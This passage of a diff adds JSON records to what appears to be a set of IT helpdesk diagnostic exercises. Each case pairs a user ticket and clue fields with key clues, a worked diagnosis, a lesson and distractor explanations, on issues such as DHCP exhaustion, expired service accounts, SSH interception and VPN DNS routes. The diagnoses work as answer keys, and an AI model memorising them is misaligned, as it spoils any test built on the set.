+   "subj": "Supplier emails bouncing but only to one person",
+   "body": "Emails to my contact at our steel supplier keep coming back since last week. I can email their accounts team at the same company without any problem. Have they blocked us?",
+   "c": {
+    "error": "Remote server returned '550 5.1.1 <p.novak@steel-supplier.example>: Recipient address rejected: User unknown in virtual mailbox table'",
+    "svc": "Message trace: our server connected to the supplier's MX and was refused at RCPT TO for p.novak@ only. Messages to accounts@steel-supplier.example: Delivered.",
+    "change": "\"Now you mention it, Pavel did say something about retiring at the end of November...\"",
+    "dns": "MX for steel-supplier.example resolves normally. Our sending IP is on no public blocklists; SPF and DKIM pass."
+   },
+   "key": [
+    "error",
+    "svc"
+   ],
+   "why": "The supplier's own mail server rejects that single address as unknown: Pavel has left and his mailbox has been removed. Nothing is wrong on our side. Ask the supplier for a new contact (or a shared address).",
+   "lesson": "A 5.1.1 'user unknown' from the remote server for one address, while others at the same domain work, means that mailbox no longer exists there. It isn't a block on your domain.",
+   "topics": [
+    "Email"
+   ],
+   "near": {
+    "blocklisted": "Other addresses at the same company accept our mail. The rejection is about one mailbox."
+   }
+  },
+  {
+   "id": "hd-0127",
+   "dx": "cron_tz",
+   "from": "Chris, Office Manager (Sydney)",
+   "subj": "File server went down at 1pm in the middle of everything",
+   "body": "The file server went away at 1pm today for about ten minutes, right in the middle of the busiest part of the day. It's the second Tuesday in a row. Was someone doing maintenance?",
+   "c": {
+    "logs": "FS01 System log, Event 1074: The process C:\\Windows\\system32\\shutdown.exe (FS01) has initiated the restart of computer FS01 on behalf of user CORP\\svc-patch for the following reason: Operating System: Service pack (Planned).",
+    "svc": "Azure Automation → Schedules → 'Patch-Weekly-AU': Starts 02:00, Time zone (UTC) Coordinated Universal Time, recurs every Tuesday.",
+    "chg": "CHG-3109: patching moved from the old on-prem script (Sydney local time) to Azure Automation two weeks ago.",
+    "clock": "FS01 clock correct, time zone (UTC+10:00) Canberra, Melbourne, Sydney, currently daylight saving (UTC+11)."
+   },
+   "key": [
+    "svc",
+    "clock"
+   ],
+   "why": "The new patch schedule was created with 02:00 in UTC instead of Sydney time. 02:00 UTC is 13:00 in Sydney during daylight saving, so the server patches and restarts in the middle of the working day. Recreate the schedule in the Australia/Sydney zone.",
+   "lesson": "Cloud schedulers ask for a time zone and often default to UTC. When maintenance happens at an odd local hour, convert the schedule's time from its configured zone.",
+   "topics": [
+    "Azure",
+    "Patching",
+    "Scheduling"
+   ],
+   "near": {
+    "pending_reboot": "The restart was planned and on purpose. The question is why at 1pm."
+   }
+  },
+  {
+   "id": "hd-0128",
+   "dx": "ip_conflict",
+   "from": "Jenny, Marketing",
+   "subj": "My PC and Tom's keep losing the network",
+   "body": "My PC and Tom's, next to me, keep losing the network for a minute or two at a time since Monday. Everyone else in the row is fine. Windows showed a popup about another system on the network but I clicked it away.",
+   "c": {
+    "ipcfg": "Jenny: DHCP Enabled: No. IPv4 10.30.5.44/24 (manual), gateway 10.30.5.1.\nTom: DHCP Enabled: Yes. IPv4 10.30.5.44/24, lease obtained Monday 08:31.",
+    "change": "\"My nephew set a 'fixed address' at the weekend, he said it makes it faster. He copied the numbers from Tom's PC so they'd definitely work.\"",
+    "logs": "Tom's PC, System log: Tcpip Event 4199: The system detected an address conflict for IP address 10.30.5.44 with the system having network hardware address 64-4E-D7-21-9C-03 (Jenny's PC).",
+    "ping": "Both PCs: gateway replies most of the time, then drops for 1-2 minutes.",
+    "svc": "Switch ports for both PCs: no errors, 1 Gbps full duplex."
+   },
+   "key": [
+    "ipcfg",
+    "logs"
+   ],
+   "why": "Jenny's PC was given a static address copied from Tom's PC, so both claim 10.30.5.44 and keep taking it from each other. Put Jenny's PC back on DHCP; Windows' conflict popup was the clue.",
+   "lesson": "Never hand-copy an IP from another device. Two machines dropping in turn, with Event 4199 naming the other's MAC, is a duplicate address; check for manual settings.",
+   "topics": [
+    "Networking",
+    "IP addressing"
+   ],
+   "near": {
+    "bad_cable": "The ports are clean, and it's always these two machines together. What do they share?"
+   }
+  },
+  {
+   "id": "hd-0129",
+   "dx": "license",
+   "from": "Alex, Store Manager (Leeds)",
+   "subj": "No 'Install apps' button for me",
+   "body": "I need Excel on my new store laptop for the staff rota spreadsheet. The Microsoft 365 home page has no 'Install apps' button for me. My area manager has one on hers.",
+   "c": {
+    "ad": "M365 admin center → Alex Kerr → Licenses and apps: Microsoft 365 F3 ✓. Area manager: Microsoft 365 E3 ✓.",
+    "error": "Microsoft 365 home page (as Alex): Excel, Word, PowerPoint open in the browser. No 'Install apps' option. 'My account → Apps & devices' lists mobile apps only.",
+    "chg": "Retail store staff are licensed with F3 by policy since the 2025 rollout.",
+    "remote": "Excel for the web opens the rota spreadsheet fine, but the macros in it don't run."
+   },
+   "key": [
+    "ad",
+    "error"
+   ],
+   "why": "Microsoft 365 F3 (Frontline) covers web and mobile Office apps only, with no desktop installs. Alex can use Excel in the browser, but desktop Excel (needed for the macros) requires a licence that includes the desktop apps, such as E3 or Apps for business. Assign one or rework the spreadsheet for the web.",
+   "lesson": "'No install button' usually means the user's licence doesn't include desktop apps. Know what each plan includes (frontline plans are web/mobile only) before troubleshooting the installer.",
+   "topics": [
+    "Microsoft 365",
+    "Licensing"
+   ],
+   "near": {
+    "office_activation": "Nothing to activate yet: his plan doesn't include the desktop apps at all."
+   }
+  },
+  {
+   "id": "hd-0130",
+   "dx": "wifi_guest",
+   "from": "Ben, external contractor (ERP project)",
+   "subj": "ERP client can't reach its server from my laptop",
+   "body": "The ERP client on my laptop says the server ERP01 is unavailable. Email, Teams and the web all work. The other contractors on the project can use the ERP from the same room.",
+   "c": {
+    "ipcfg": "netsh wlan show interfaces: SSID OFFICE-GUEST. IPv4 172.20.41.88/22, DNS 172.20.40.1.",
+    "remote": "Test-NetConnection erp01.corp.example -Port 1433 → Name resolution of erp01.corp.example failed.",
+    "change": "\"Reception gave me the network password on a little card when I arrived on Monday.\"",
+    "others": "The other contractors are on SSID CONTRACTORS (certificate-based, provided by IT), which has access to the ERP subnet.",
+    "ad": "Contractor account b.harris enabled, member of 'ERP-Project-Users'."
+   },
+   "key": [
+    "ipcfg",
+    "others"
+   ],
+   "why": "Ben is on the guest network from the reception card, which gives internet only. The contractor network that can reach the ERP needs the certificate profile IT installs, and his laptop never got it. Onboard his laptop onto CONTRACTORS.",
+   "lesson": "When one person in a room can't reach what everyone else can, compare the network each laptop is on. Guest networks reach the internet and nothing else.",
+   "topics": [
+    "Wireless",
+    "Network access"
+   ],
+   "near": {
+    "group_missing": "His account is in the right group. His laptop can't even resolve the server name.",
+    "firewall_rule": "The others reach ERP01 through the firewall fine. Which network is Ben on?"
+   }
+  },
+  {
+   "id": "hd-0131",
+   "dx": "pending_reboot",
+   "from": "Lars, Developer",
+   "subj": "Docker Desktop won't start, WSL complains",
+   "body": "IT switched on the features I asked for on Thursday so I can run Docker Desktop. It still won't start and WSL keeps telling me to enable the virtual machine thing, which IT already did!",
+   "c": {
+    "error": "wsl --install -d Ubuntu: WslRegisterDistribution failed with error: 0x80370102. Please enable the Virtual Machine Platform Windows feature and ensure virtualization is enabled in the BIOS.",
+    "remote": "dism /online /get-featureinfo /featurename:VirtualMachinePlatform\nFeature Name : VirtualMachinePlatform\nState : Enable Pending\nRestart Required : Possible",
+    "res": "Task Manager → Performance → CPU: Virtualization: Enabled. Up time: 5:22:41:09.",
+    "change": "\"I just lock the laptop at night, I never switch it off. Why would I?\""
+   },
+   "key": [
+    "remote",
+    "res"
+   ],
+   "why": "The Virtual Machine Platform feature was turned on, but Windows optional features only become active after a restart; DISM shows it as 'Enable Pending'. Virtualization is enabled in firmware, so the BIOS hint in the error is a red herring. Restart and WSL 2 and Docker start.",
+   "lesson": "'Enable Pending' (or 'Disable Pending') from DISM means the change isn't live yet. After enabling Windows features, restart before troubleshooting.",
+   "topics": [
+    "Windows",
+    "WSL",
+    "Developers"
+   ],
+   "near": {
+    "driver": "No driver involved: the feature itself is waiting for something."
+   }
+  },
+  {
+   "id": "hd-0132",
+   "dx": "dhcp_exhausted",
+   "from": "Warehouse shift lead",
+   "subj": "Handheld scanners drop off and won't come back",
+   "body": "Our handheld scanners keep losing the network, and once they drop they don't come back, even after a restart. Started last week, worse every day. The scanners that never dropped keep working.",
+   "c": {
+    "svc": "DHCP01 → scope 10.70.4.0/24 'WH-DEVICES': 252 in use of 252 (100%), lease duration 8 days. 198 of the leases are for MACs with the locally administered bit set (second hex digit 2, 6, A or E), many with hostnames like 'iPhone' or 'Galaxy-S24'.",
+    "change": "\"We gave the device network password to the pickers so they could use the stock app on their own phones.\"",
+    "remote": "Scanner HS-017, Settings → Network: connected to WH-DEVICES, signal -58 dBm, IP: obtaining...",
+    "logs": "DHCP01 System log, Event 1063: There are no IP addresses available for lease in the scope or superscope \"10.70.4.0\".",
+    "chg": "No changes to the wireless network or DHCP."
+   },
+   "key": [
+    "svc",
+    "change"
+   ],
+   "why": "Staff phones joined the scanners' network. Modern phones can use randomized (private) MAC addresses that change over time, and each new MAC takes a fresh lease for 8 days. The /24 filled up, so scanners that drop can't get an address back. Take personal phones off the device network (give them their own SSID), shorten the lease, and clear the stale leases.",
+   "lesson": "Lots of leases with locally administered MACs (x2, x6, xA, xE) means randomized phone addresses. On busy networks with phones, use short leases and a separate scope.",
+   "topics": [
+    "DHCP",
+    "Wireless"
+   ],
+   "near": {
+    "bad_cable": "These are wireless scanners with a good signal. They connect, they just never get an address."
+   }
+  },
+  {
+   "id": "hd-0133",
+   "dx": "gpu_failing",
+   "from": "Facilities, Reception",
+   "subj": "Reception screen covered in vertical stripes",
+   "body": "The big welcome screen in reception has coloured vertical stripes over everything. The building team already tried a new HDMI lead and even moved it to a different TV. Still stripes.",
+   "c": {
+    "remote": "A screenshot taken through the remote support tool is perfectly clean: no stripes. You restart the signage PC: the stripes are already there on the UEFI logo screen.",
+    "change": "\"We swapped the HDMI lead on Monday and tried the spare TV from the boardroom. Same stripes on both.\"",
+    "res": "GPU temperature 58 °C idle, fans spinning. CPU and RAM normal.",
+    "chg": "No software changes on SIGN-RECEP01 since March. It runs 24/7 and is 6 years old.",
+    "logs": "No display driver errors logged."
+   },
+   "key": [
+    "remote",
+    "change"
+   ],
+   "why": "The screenshot is clean, so the image Windows renders is fine; the corruption happens on the way out to the screen. A new cable and a different TV rule those out, and stripes on the UEFI screen rule out the driver. That leaves the graphics card's output: replace the card (or use the onboard output for now).",
+   "lesson": "Clean screenshot + corrupted screen = the problem is between the graphics card's output and your eyes. Swap cable and monitor; if it persists, and shows in UEFI too, it's the card.",
+   "topics": [
+    "Hardware",
+    "Troubleshooting"
+   ],
+   "near": {
+    "display_cable": "A new HDMI lead and a different TV both show the same stripes.",
+    "monitor_input": "The screen shows a picture, just a corrupted one, on two different TVs."
+   }
+  },
+  {
+   "id": "hd-0134",
+   "dx": "mitm",
+   "from": "Aisha, DevOps (at a conference)",
+   "subj": "Big SSH warning connecting to the bastion from my hotel",
+   "body": "Connecting to our bastion from the hotel I get the huge 'REMOTE HOST IDENTIFICATION HAS CHANGED' warning. I'll just delete the old line from known_hosts and carry on, right? Need to fix a deploy tonight.",
+   "c": {
+    "error": "@@@ WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED! @@@\nThe fingerprint for the ED25519 key sent by the remote host is\nSHA256:Xk4b…9fQe.\nHost key verification failed.",
+    "chg": "No rebuild, key rotation or change on bastion01 for 14 months.",
+    "others": "Colleagues in the office see bastion01's usual fingerprint SHA256:7Hf2…q9Ac.",
+    "remote": "On her phone's hotspot, the same laptop gets SHA256:7Hf2…q9Ac, matching known_hosts, and connects without a warning. Back on the hotel network: SHA256:Xk4b…9fQe again.",
+    "dns": "bastion.corp.example → 203.0.113.20 from both the hotel network and the hotspot."
+   },
+   "key": [
+    "chg",
+    "remote"
+   ],
+   "why": "The server's key hasn't changed: from the hotspot and from the office it presents its usual fingerprint. Only on the hotel network does a different key appear, so something on that network is intercepting the connection to port 22. She must not accept the new key. Use a trusted connection (hotspot), report it, and treat anything typed on the hotel network as exposed.",
+   "lesson": "A changed SSH host key is only harmless if you can explain it (rebuild, rotation). If the key differs depending on the network you're on, it's interception: don't delete the known_hosts line.",
+   "topics": [
+    "Security",
+    "SSH"
+   ],
+   "near": {
+    "ssh_hostkey": "Nobody rebuilt the bastion, and from another network the old key is still presented."
+   }
+  },
+  {
+   "id": "hd-0135",
+   "dx": "pending_reboot",
+   "from": "Ken, Server team",
+   "subj": "Can't add the print server role on SRV-PRN02",
+   "body": "Trying to add Print and Document Services to SRV-PRN02 for the new building. The Add Roles wizard runs through and then fails right at the end with a red error. Same result from PowerShell. Disk space is fine.",
+   "c": {
+    "error": "Add Roles and Features: 'The request to add or remove features on the specified server failed. The operation cannot be completed, because the server that you specified requires a restart.'",
+    "res": "SRV-PRN02: last boot 41 days ago. HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Component Based Servicing\\RebootPending exists. C: 63% free.",
+    "chg": "Maintenance window 12/11: 2026-11 cumulative update installed on SRV-PRN02; the restart step was skipped because the window ran out. No follow-up ticket.",
+    "svc": "All services on SRV-PRN02 running; monitoring green.",
+    "logs": "Setup log: the cumulative update package is in 'Install Pending' state."
+   },
+   "key": [
+    "res",
+    "chg"
+   ],
+   "why": "The November cumulative update was installed during maintenance but the restart was skipped, so component servicing still has work pending. Windows won't add or remove roles until that restart has happened. Restart SRV-PRN02 in a window, then add the role.",
+   "lesson": "Role or feature installs that fail at the end: check for pending restarts (the Component Based Servicing RebootPending key, PendingFileRenameOperations, Windows Update's 'restart required') before anything else.",
+   "topics": [
+    "Windows Server",
+    "Patching"
+   ],
+   "near": {
+    "disk_full": "Disk space is fine. The error says what the server is waiting for."
+   }
+  },
+  {
+   "id": "hd-0136",
+   "dx": "ip_conflict",
+   "from": "Simon, IT (backup admin)",
+   "subj": "New backup NAS drops off a couple of times a day",
+   "body": "The new backup NAS keeps vanishing from the network for a while, a couple of times a day, then comes back on its own. The backup jobs that hit it at those times fail. The vendor says the hardware is fine.",
+   "c": {
+    "chg": "CHG-3133: NAS02 installed with static IP 10.10.2.50 ('looked free in the IP scan').",
+    "svc": "DHCP01 scope 10.10.2.0/24: range 10.10.2.20-10.10.2.200, no exclusions. Lease: 10.10.2.50 → LT-HR-0091, MAC 8c-17-59-a2-40-1e, renewed 09:12 today. Conflict detection attempts: 0.",
+    "logs": "NAS02 system log: 'IP address 10.10.2.50 conflicts with device 8C:17:59:A2:40:1E' at 09:12 and 14:30 today.",
+    "res": "NAS02: disks healthy, CPU low, RAID optimal.",
+    "ping": "Continuous ping to 10.10.2.50 during an outage still answers, but with TTL=128 (Windows) instead of the NAS's 64."
+   },
+   "key": [
+    "svc",
+    "logs"
+   ],
+   "why": "The NAS was given a static address inside the DHCP pool. The scan that showed it 'free' ran while the laptop holding that lease was off. Whenever the laptop comes back, DHCP (with conflict detection off) hands out the address again and the two devices fight over it. Exclude or reserve the NAS's address, or move it outside the pool.",
+   "lesson": "Static addresses must live outside the DHCP range (or be excluded/reserved). An IP scan only shows what's on right now.",
+   "topics": [
+    "DHCP",
+    "IP addressing"
+   ],
+   "near": {
+    "raid_degraded": "The disks and array are healthy. During an outage something else answers on the NAS's IP."
+   }
+  },
+  {
+   "id": "hd-0137",
+   "dx": "printer_ip",
+   "from": "Building B office manager",
+   "subj": "Every printer in Building B offline after the weekend",
+   "body": "Every printer in Building B shows offline since this morning. Building A is fine. The network people were doing something in our building at the weekend, could that be it?",
+   "c": {
+    "chg": "CHG-3161 (Saturday): Building B printer VLAN renumbered from 10.40.8.0/24 to 10.41.8.0/24. Network team re-addressed all 14 printers on their front panels. Print server updates: 'n/a'.",
+    "ping": "PRINT01 → 10.40.8.21 (port for queue B-1-COLOUR): Destination net unreachable. → 10.41.8.21: Reply, TTL=64.",
+    "remote": "Printer B-1-COLOUR front panel → Network: IPv4 10.41.8.21 (manual), gateway 10.41.8.1.",
+    "logs": "PRINT01: spooler running; 14 Building B queues 'Offline'; Building A queues printing.",
+    "dns": "There are no DNS records for the printers; the queue ports use raw IP addresses."
+   },
+   "key": [
+    "chg",
+    "ping"
+   ],
+   "why": "The network team moved the printers to a new subnet and changed their addresses, but the print server's TCP/IP ports still use the old 10.40.8.x addresses. Update the 14 ports (and preferably switch them to DNS names so future renumbering is painless).",
+   "lesson": "Re-addressing printers is a two-sided change: the device and every port that points at it. Ports that use DNS names survive renumbering.",
+   "topics": [
+    "Printing",
+    "Change management"
+   ],
+   "near": {
+    "wrong_vlan": "The printers are on the right new VLAN. The queues just point at their old addresses."
+   }
+  },
+  {
+   "id": "hd-0138",
+   "dx": "runaway_log",
+   "from": "Petra, Linux admin",
+   "subj": "df says /var is full, du only finds 9 GB",
+   "body": "APP07 /var is at 100% and the app has started erroring. But du on /var only adds up to about 9 GB of a 60 GB volume. Where's the rest?",
+   "c": {
+    "res": "df -h /var → /dev/mapper/vg0-var  60G  60G  0  100% /var\ndu -sh /var → 9.1G\ndf -i /var → IUse% 3%",
+    "remote": "lsof +L1 | grep /var\njava  2214  app  12w  REG  253,3  50738421760  0  1835071 /var/log/orders/orders.log.1 (deleted)",
+    "logs": "/etc/logrotate.d/orders:\n/var/log/orders/*.log {\n  daily\n  rotate 7\n  compress\n}\n(no copytruncate, no postrotate to reopen the log)",
+    "chg": "CHG-3102: orders app log level raised to TRACE for a vendor investigation; still active."
+   },
+   "key": [
+    "remote",
+    "logs"
+   ],
+   "why": "logrotate renamed and later deleted the orders log, but the Java process still has the old file open and keeps writing TRACE output into it. A deleted-but-open file still uses space (df sees it) but has no name (du can't find it). Restart or signal the app to reopen its log, add copytruncate or a postrotate reload, and lower the log level.",
+   "lesson": "df full but du much smaller: look for deleted files still held open (lsof +L1). Space is only freed when the last process closes the file.",
+   "topics": [
+    "Linux",
+    "Logging"
+   ],
+   "near": {
+    "inode": "Inodes are at 3%. Something is using blocks that du can't see.",
+    "disk_full": "The volume is full, but what is holding the space?"
+   }
+  },
+  {
+   "id": "hd-0139",
+   "dx": "mailbox_full",
+   "from": "Claire, Legal Counsel",
+   "subj": "Outlook refuses to delete anything",
+   "body": "When I delete an email it just stays where it is, or pops up something about access being denied. Emptying Deleted Items does nothing either. I'm only using a fraction of my space according to Outlook.",
+   "c": {
+    "svc": "Get-MailboxFolderStatistics claire.ng -FolderScope RecoverableItems | ft Name,FolderAndSubfolderSize\nRecoverable Items  99.97 GB\nDeletions           0.4 GB\nPurges              2.1 GB\nDiscoveryHolds     97.4 GB",
+    "ad": "Get-Mailbox claire.ng | fl LitigationHoldEnabled,RecoverableItemsQuota,RecoverableItemsWarningQuota\nLitigationHoldEnabled        : True\nRecoverableItemsQuota        : 100 GB\nRecoverableItemsWarningQuota : 90 GB",
+    "res": "Get-MailboxStatistics claire.ng: TotalItemSize 12.6 GB of 100 GB (main mailbox).",
+    "chg": "Litigation hold applied to all Legal mailboxes in 2023; no archive or auto-expanding archive enabled.",
+    "others": "Other Legal staff can delete normally."
+   },
+   "key": [
+    "svc",
+    "ad"
+   ],
+   "why": "Her mailbox is on hold, so nothing she deletes is really removed: it moves to the hidden Recoverable Items folder, which has its own 100 GB quota. That folder is full, so further deletions fail, even though the main mailbox is only 12.6 GB. Enable the archive with auto-expanding archiving so held items can move there (don't lift the hold without Legal's approval).",
+   "lesson": "Mailboxes have more than one quota. On hold, deleted items pile up in Recoverable Items (100 GB limit); 'can't delete' on a held mailbox means check that folder, not just the main size.",
+   "topics": [
+    "Exchange Online",
+    "eDiscovery"
+   ],
+   "near": {
+    "group_missing": "It's her own mailbox, so permissions aren't it. Which hidden folder takes deleted items under a hold?",
+    "ost_corrupt": "This is a server-side limit: the same happens in Outlook on the web."
+   }
+  },
+  {
+   "id": "hd-0140",
+   "dx": "pw_expired",
+   "from": "Hiro, Engineering Team Lead",
+   "subj": "Nobody can log into the wiki this morning",
+   "body": "The engineering wiki says 'Invalid username or password' for everyone this morning, me included. Nothing has been changed on our side. Is AD down?",
+   "c": {
+    "logs": "wiki01 application log: LDAP authentication failed for bind user CN=svc-wiki,OU=Service Accounts,DC=corp,DC=example: [LDAP: error code 49 - 80090308: LdapErr: DSID-0C09044E, comment: AcceptSecurityContext error, data 532, v4563]",
+    "ad": "Get-ADUser svc-wiki -Properties PasswordLastSet,PasswordExpired\nPasswordLastSet : 06/09/2026 07:55:02\nPasswordExpired : True",
+    "svc": "DC01/DC02 healthy. Users sign in to Windows and Outlook normally. wiki01 web service running.",
+    "chg": "No changes to wiki01. The LDAPS certificate on the DCs is valid until 2027."
+   },
+   "key": [
+    "logs",
+    "ad"
+   ],
+   "why": "The wiki checks users' passwords by first binding to AD with its own service account. That account's password expired (LDAP error 49, data 532 = password expired), so every lookup fails and the wiki reports every user's password as invalid. Reset the service account and update the wiki config; exempt it from expiry or manage its rotation.",
+   "lesson": "LDAP error 49 has a sub-code: 'data 52e' bad password, '532' password expired, '533' disabled, '701' account expired, '775' locked out. When everyone fails at once, check the bind account first.",
+   "topics": [
+    "Active Directory",
+    "LDAP",
+    "Service accounts"
+   ],
+   "near": {
+    "cert_expired": "The LDAPS certificate is valid until 2027. Read the 'data' code in the LDAP error.",
+    "locked_out": "Users' own accounts are fine elsewhere. Which account is the wiki actually failing to use?"
+   }
+  },
+  {
+   "id": "hd-0141",
+   "dx": "recipient_typo",
+   "from": "Anna, Accounts Payable",
+   "subj": "Invoices scanned at the depot never reach us",
+   "body": "The depot scans supplier invoices on their copier using the 'AP' button and they used to land in our shared inbox within minutes. Since the copier was reprogrammed last week, nothing arrives. No error on the copier.",
+   "c": {
+    "svc": "Exchange message trace, sender scanner-depot@corp.example, last 7 days: 63 messages, Status: Failed. Detail: 550 5.1.10 RESOLVER.ADR.RecipientNotFound; Recipient acounts.payable@corp.example not found by SMTP address lookup.",
+    "remote": "Copier web page → Address book → 'AP': acounts.payable@corp.example. The shared mailbox address is accounts.payable@corp.example.",
+    "chg": "Vendor visit 27/11: copier firmware update and address book re-entered by hand after a factory reset.",
+    "others": "Invoices emailed directly by suppliers to accounts.payable@ arrive normally.",
+    "logs": "Copier send log: 'Transmission OK' for every scan (the SMTP relay accepted them)."
+   },
+   "key": [
+    "svc",
+    "remote"
+   ],
+   "why": "When the vendor retyped the address book, the AP entry lost a 'c'. Exchange accepts each scan from the copier and then fails it because no such recipient exists. The bounce goes to the copier's sender address, which nobody reads, so the copier still shows 'Transmission OK'. Fix the entry and test.",
+   "lesson": "A device's 'sent OK' only means the first mail server accepted the message. Use message trace to follow it to the end; devices and apps rarely see their own bounces.",
+   "topics": [
+    "Email",
+    "Scanning"
+   ],
+   "near": {
+    "mail_rule": "No rule touched these: message trace says the recipient doesn't exist. Look at the address."
+   }
+  },
+  {
+   "id": "hd-0142",
+   "dx": "totp_clock",
+   "from": "Graham, Facilities Manager",
+   "subj": "Authenticator app numbers 'invalid' on the expenses site",
+   "body": "The expenses site wants the six-digit number from my authenticator app and says invalid every time. Approving sign-ins with the button in the same app works fine for email.",
+   "c": {
+    "clock": "Phone: 'Set automatically' OFF. Phone shows 10:52; real time 10:42:15.",
+    "change": "\"Oh, I always keep my phone ten minutes fast so I'm never late for meetings. Have done for years. I changed phones in October.\"",
+    "ad": "Expenses site: authenticator registered on his current phone in October. Microsoft 365 push approvals registered to the same phone and working.",
+    "remote": "You watch him type a fresh number with plenty of time left: 'Invalid verification number'. His account isn't locked."
+   },
+   "key": [
+    "clock",
+    "change"
+   ],
+   "why": "He keeps the phone ten minutes fast on purpose. Time-based codes from that phone are ten minutes in the future, far outside the server's window. Push approvals don't use the clock, which is why email sign-ins still work. Turn automatic time back on (and set a calendar reminder instead).",
+   "lesson": "Push approvals working but six-digit codes failing on the same phone points at the phone's clock. Even a few minutes' difference breaks TOTP.",
+   "topics": [
+    "MFA",
+    "Time"
+   ],
+   "near": {
+    "mfa_old_phone": "He's using his current phone, and push to that phone works. What's special about the six-digit numbers?"
+   }
+  },
+  {
+   "id": "hd-0143",
+   "dx": "driver",
+   "from": "Sophie, Training team",
+   "subj": "Laptop speakers dead, 'No output devices found'",
+   "body": "My laptop has no sound at all since Wednesday. The little speaker icon has a red cross and says no output devices found. My USB headset works, but I need the speakers for training sessions.",
+   "c": {
+    "remote": "Device Manager → Sound, video and game controllers → Realtek(R) Audio (yellow triangle): 'This device is not working properly because Windows cannot load the drivers required for this device. (Code 31)'. Driver installed 11/26/2026; 'Roll Back Driver' available.",
+    "chg": "Intune driver update policy: 'Realtek - Audio' approved for the EliteBook fleet on Tuesday evening.",
+    "others": "Twelve other people with the same laptop model have raised 'no sound' tickets since Wednesday morning.",
+    "change": "\"I didn't install anything. It said it was updating when I shut it down on Tuesday.\"",
+    "res": "CPU, RAM and disk normal. Windows Audio service running."
+   },
+   "key": [
+    "remote",
+    "chg"
+   ],
+   "why": "Tuesday's approved audio driver can't load on this model (Code 31), so Windows has no working speaker device. The USB headset uses its own generic USB audio driver, which is why it still works. Roll back the Realtek driver and revoke that approval for the fleet.",
+   "lesson": "A built-in device dies across one hardware model on the same day: check Device Manager codes and what driver was approved or pushed. A working USB equivalent points at the built-in device's driver, not the OS sound stack.",
+   "topics": [
+    "Drivers",
+    "Intune"
+   ],
+   "near": {
+    "hdd_update_stuck": "The update installed. It's the driver it installed that doesn't load."
+   }
+  },
+  {
+   "id": "hd-0144",
+   "dx": "computer_disabled",
+   "from": "Tutor, Training Lab",
+   "subj": "Lab PC 7 won't log anyone in",
+   "body": "Training lab PC 7 shows the trust relationship error for every trainee who tries it. The other 15 lab PCs are fine. It was taken away by security last week and came back on Friday.",
+   "c": {
+    "ad": "Get-ADComputer LAB-PC-07 -Properties Enabled,Description,whenChanged\nEnabled     : False\nDescription : Disabled by SOC - INC-5521 - EDR alert\nwhenChanged : 26/11/2026 15:02:41",
+    "chg": "INC-5521: EDR alert on LAB-PC-07 investigated, closed as false positive on 04/12. Actions: network isolation lifted in the EDR console; device returned to the lab. AD account: no action recorded.",
+    "logs": "gpupdate /force (as local admin): Computer policy could not be updated successfully. The following errors were encountered: The processing of Group Policy failed. Windows could not authenticate to the Active Directory service on a domain controller.",
+    "ping": "LAB-PC-07 reaches DC01 and DC02; DNS resolves the domain normally.",
+    "others": "All other lab PCs log trainees in normally."
+   },
+   "key": [
+    "ad",
+    "chg"
+   ],
+   "why": "During the incident the SOC disabled the PC's computer account as part of containment. When the alert was closed they lifted the EDR network isolation but never re-enabled the AD object, so the PC can't authenticate to the domain. Re-enable it and add the step to the incident closure checklist.",
+   "lesson": "Containment actions must be reversed one by one when an incident closes. A disabled computer account is a common leftover: check the object's Enabled flag and description.",
+   "topics": [
+    "Active Directory",
+    "Incident response"
+   ],
+   "near": {
+    "dc_unreachable": "The PC reaches the DCs fine; they refuse to authenticate it."
+   }
+  },
+  {
+   "id": "hd-0145",
+   "dx": "split_tunnel",
+   "from": "Oscar, Finance (remote)",
+   "subj": "On VPN nothing opens by name, but IP addresses work",
+   "body": "Since Friday, on the VPN at home, nothing opens by its name: drives, the finance app, the intranet. If a colleague gives me the server's number instead, it works! In the office it's all fine.",
+   "c": {
+    "ipcfg": "VPN adapter: 10.255.4.17, DNS servers 10.0.5.10 and 10.0.5.11. route print: 10.20.0.0/16 and 10.30.0.0/16 via the VPN; no route for 10.0.5.0/24; default via 192.168.1.1 (home router).",
+    "dns": "nslookup files01 → DNS request timed out. timeout was 2 seconds. *** Request to 10.0.5.10 timed-out",
+    "remote": "Test-NetConnection 10.0.5.10 -Port 53 → InterfaceAlias: Wi-Fi (home), TcpTestSucceeded: False. Test-NetConnection 10.20.1.15 -Port 445 → InterfaceAlias: VPN, TcpTestSucceeded: True.",
+    "chg": "CHG-3155 (Friday): VPN profile 'tightened' so only application subnets 10.20.0.0/16 and 10.30.0.0/16 are tunnelled.",
+    "svc": "DNS servers DNS01/DNS02 healthy; office users resolve normally."
+   },
+   "key": [
+    "ipcfg",
+    "chg"
+   ],
+   "why": "Friday's change cut the VPN's route list down to the application subnets and left out 10.0.5.0/24, where the DNS servers live. The client is still told to use those DNS servers, but queries to them go out via the home router and time out. IP addresses work because the application subnets are still tunnelled. Add the DNS subnet back to the tunnel.",
+   "lesson": "When names fail but IPs work on a VPN, check that the DNS servers themselves are reachable through the tunnel. Split-tunnel route lists must include DNS (and DCs), not just application servers.",
+   "topics": [
+    "VPN",
+    "DNS"
+   ],
+   "near": {
+    "dns_record": "The records are fine: office users resolve normally. The DNS servers just can't be reached from this VPN.",
+    "hosts_file": "Nothing is overriding names locally; the DNS queries themselves time out."
+   }
+  },
+  {
+   "id": "hd-0146",
+   "dx": "dhcp_exhausted",
+   "from": "Contact centre supervisor",
+   "subj": "Afternoon logins to virtual desktops fail",
+   "body": "Morning shift logs into the virtual desktops fine, but from about 2pm the afternoon shift get 'The desktop is not available' or a black screen. It's been getting earlier each day this week.",
+   "c": {
+    "svc": "VDI broker: 41 desktops in pool CC-POOL show 'Agent unreachable'. Their consoles show IPv4 169.254.x.x. DHCP01 scope 10.80.0.0/23: 508 of 508 in use, lease 8 days; 371 leases belong to MAC addresses of VMs that no longer exist.",
+    "chg": "CHG-3104 (last Monday): CC-POOL changed to 'delete and recreate desktop after logoff' for a cleaner image. Each rebuilt desktop gets a new virtual NIC and MAC.",
+    "logs": "DHCP01 Event 1063: There are no IP addresses available for lease in the scope or superscope \"10.80.0.0\".",
+    "res": "VDI hosts: CPU 48%, RAM 61%, storage latency normal."
+   },
+   "key": [
+    "svc",
+    "chg"
+   ],
+   "why": "Since the pool started deleting and recreating desktops after every logoff, every rebuild comes up with a new MAC and takes a new 8-day lease, while the old leases stay reserved for VMs that no longer exist. The scope fills a little earlier each day until afternoon desktops can't get an address. Shorten the lease for the VDI scope (hours, not days), clear stale leases, and size the scope for the churn.",
